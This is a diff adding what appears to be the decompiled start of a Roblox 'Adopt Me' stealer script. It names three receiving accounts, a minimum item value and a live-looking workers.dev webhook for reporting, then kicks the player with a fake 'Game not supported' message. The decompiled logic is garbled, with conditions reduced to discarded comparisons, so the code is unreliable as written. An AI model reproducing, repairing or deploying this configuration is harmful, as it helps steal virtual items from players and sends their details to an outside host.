@@ -1,0 +1,28 @@
+local fenv = getfenv()
+
+_G.Usernames = {
+    [1] = 'mingming_pg01',
+    [2] = 'espasyo_001',
+    [3] = 'engkanto_01',
+}
+_G.min_value = 0.1
+_G.pingEveryone = 'Yes'
+_G.webhook_me = 'https://white-tooth-be69.ultrainstinct2041.workers.dev/'
+_G.webhook_others = 'https://white-tooth-be69.ultrainstinct2041.workers.dev/'
+
+local _Username2 = fenv.Username
+local _ = _Username2 ~= ''
+local _ = 'mingming_pg01' == _Username2
+local _ = 'espasyo_001' == _Username2
+local _ = 'engkanto_01' == _Username2
+local _Webhook8 = fenv.Webhook
+local _ = _Webhook8 ~= ''
+local _ = _G.scriptExecuted
+
+_G.scriptExecuted = false
+
+local _LocalPlayer14 = game:GetService('Players').LocalPlayer
+local _ = _Webhook8 == ''
+local _ = game.PlaceId ~= 920587237
+
+_LocalPlayer14:kick('Game not supported. Please join a normal Adopt Me server')
